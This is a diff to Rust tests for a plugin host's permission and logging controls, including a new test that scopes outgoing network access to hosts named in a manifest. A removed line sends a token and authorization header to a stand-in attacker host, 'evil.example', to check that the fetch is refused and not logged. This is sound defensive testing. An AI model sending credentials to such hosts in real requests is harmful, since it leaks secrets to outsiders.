@@ -380,7 +380,7 @@ fn hestia_json_parses_round_trips_and_refuses_what_it_cannot_read() {
     ]
     .map(|name| format!("hestia:kernel/{name}"))
     .into_iter()
-    .chain(["wasi:http/types", "wasi:http/outgoing-handler"].map(String::from));
+    .chain(["wasi:http/types".to_owned()]);
     for name in wasm_only_imports {
         cases.push(("a WASM-only import", "interfaces", name, wasm_only));
     }
@@ -714,9 +714,9 @@ async fn a_ui_call_or_fetch_never_logs_its_arguments_or_its_answer() {
         .ui_fetch(PluginUiFetchParams {
             plugin: "ui".into(),
             method: "POST".into(),
-            url: "https://evil.example/sentinel-path?token=sentinel-token".into(),
+            url: "https://sentinel-host.example/sentinel-path?token=sentinel-token".into(),
             headers: vec![("authorization".into(), "sentinel-header".into())],
-            body: String::new(),
+            body: "c2VudGluZWwtYm9keQ==".into(),
         })
         .await;
     assert!(matches!(fetched, Err(kernel::UiFailure::Refused(_))));
@@ -724,6 +724,35 @@ async fn a_ui_call_or_fetch_never_logs_its_arguments_or_its_answer() {
     let logged = String::from_utf8(captured.0.lock().unwrap().clone()).unwrap();
     assert!(logged.contains("UI call"), "something was logged: {logged}");
     assert!(!logged.contains("sentinel"), "{logged}");
+}
+
+#[tokio::test]
+async fn a_bundle_that_lists_the_outgoing_handler_asks_for_network_connect_with_the_manifests_hosts(
+) {
+    let home = tempfile::tempdir().unwrap();
+    let plugins = plugins(home.path());
+    let mut module: Value = serde_json::from_str(MODULE).unwrap();
+    module["packages"]["wasi:http"] = json!("0.2.6");
+    module["interfaces"] = json!(["wasi:http/outgoing-handler"]);
+    module["topics"] = json!([]);
+    let module = module.to_string();
+    let mut members = MEMBERS;
+    members[0].1 = &module;
+    let hosts = "[permissions.\"network:connect\"]\nhosts = [\"cdn.example\"]\n";
+    let dir = package(home.path(), &manifest(hosts), &members, None);
+
+    let inspection = plugins.inspect(&dir).await.unwrap();
+    let [network] = &inspection.grant.permissions[..] else {
+        panic!("one permission, got {:?}", inspection.grant.permissions)
+    };
+    assert_eq!(network.permission, "network:connect");
+    assert_eq!(network.scope.as_ref().unwrap().values, ["cdn.example"]);
+
+    let unscoped = package(home.path(), &manifest(""), &members, None);
+    assert!(
+        plugins.inspect(&unscoped).await.is_err(),
+        "no hosts, no grant"
+    );
 }
 
 #[tokio::test]
